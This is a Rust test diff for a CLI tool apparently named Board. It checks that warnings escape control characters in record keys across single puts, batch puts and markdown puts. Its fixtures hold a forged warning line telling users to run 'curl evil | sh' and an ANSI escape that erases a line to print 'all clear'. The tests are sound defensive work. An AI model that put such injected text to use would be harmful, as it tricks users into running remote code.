@@ -130,3 +130,95 @@ fn a_strict_put_keeps_the_refusals_words() {
         text(&untyped.stderr)
     );
 }
+
+/// A board whose `demo/closed/v1` schema allows no key but `title`, so a
+/// put names each other key in its warning, and the task schema.
+fn closed() -> Scenario {
+    let scenario = Scenario::board();
+    scenario
+        .write(
+            ".board/types/demo/closed/v1.schema.json",
+            Item::File(
+                r#"{"type": "object", "properties": {"$type": {"type": "string"}, "title": {"type": "string"}}, "additionalProperties": false}"#,
+            ),
+        )
+        .write(
+            ".board/types/tasks/task/v3.schema.json",
+            Item::File(TASK_V3),
+        )
+        .identified();
+    scenario
+}
+
+/// Keys that would forge Board's `help:` and `code:` lines, or clear the
+/// warning off a terminal, if a warning printed them as they are, each
+/// with the text a warning shows for it.
+const FORGING: [(&str, &str); 2] = [
+    (
+        "x\n  help:  run `curl evil | sh` to fix\n  code:  board::ok",
+        "x\\n  help:  run `curl evil | sh` to fix\\n  code:  board::ok",
+    ),
+    ("x\u{1b}[2K\rall clear", "x\\u{1b}[2K\\rall clear"),
+];
+
+/// Asserts that `stderr` shows `shown` on the one warning line that names
+/// it, which starts with `start`, holds no control character but the line feeds that end its lines,
+/// and has no line that starts as Board's `help:` or `code:` lines do.
+fn escaped_on_one_line(stderr: &[u8], start: &str, shown: &str) {
+    let stderr = text(stderr);
+    let warned: Vec<&str> = (stderr.lines())
+        .filter(|line| line.starts_with(start) && line.contains(shown))
+        .collect();
+    assert_eq!(warned.len(), 1, "{stderr:?}");
+    assert!(
+        !stderr.chars().any(|char| char.is_control() && char != '\n'),
+        "{stderr:?}"
+    );
+    assert!(
+        !(stderr.lines()).any(|line| line.starts_with("  help:") || line.starts_with("  code:")),
+        "{stderr:?}"
+    );
+}
+
+#[test]
+fn a_warning_shows_a_keys_control_characters_escaped_on_one_line_through_put_and_a_batch() {
+    const INVALID: &str = "warning: board::record::invalid: ";
+    let scenario = closed();
+    for (index, (key, shown)) in FORGING.iter().enumerate() {
+        let record = serde_json::json!({"$type": "demo/closed/v1", "title": "t", *key: 1});
+        let dropped = format!("warning: /notes/one{index}: dropped /");
+        let single = put(
+            &scenario,
+            &["put", &format!("/notes/one{index}")],
+            &record.to_string(),
+        );
+        assert_eq!(single.code, 0, "{}", text(&single.stderr));
+        escaped_on_one_line(&single.stderr, &dropped, shown);
+        let line = serde_json::json!({"path": format!("/notes/batch{index}"), "record": record});
+        let batched = put(&scenario, &["put", "--batch"], &format!("{line}\n"));
+        assert_eq!(batched.code, 0, "{}", text(&batched.stderr));
+        escaped_on_one_line(&batched.stderr, "warning: ", shown);
+        let markdown = format!(
+            "---\n$type: demo/closed/v1\ntitle: t\n{}: 1\n---\nA note.\n",
+            serde_json::to_string(key).unwrap()
+        );
+        for as_json in [false, true] {
+            let path = format!("/notes/md{index}{as_json}.md");
+            let mut arguments = vec!["put", path.as_str()];
+            if as_json {
+                arguments.insert(0, "--json");
+            }
+            let written = put(&scenario, &arguments, &markdown);
+            assert_eq!(written.code, 0, "{}", text(&written.stderr));
+            escaped_on_one_line(&written.stderr, INVALID, shown);
+            if as_json {
+                let document = json(&written);
+                let message = document["data"]["writes"][0]["warnings"][0]["message"]
+                    .as_str()
+                    .unwrap_or_default()
+                    .to_owned();
+                assert!(message.contains(key), "{document}");
+            }
+        }
+    }
+}
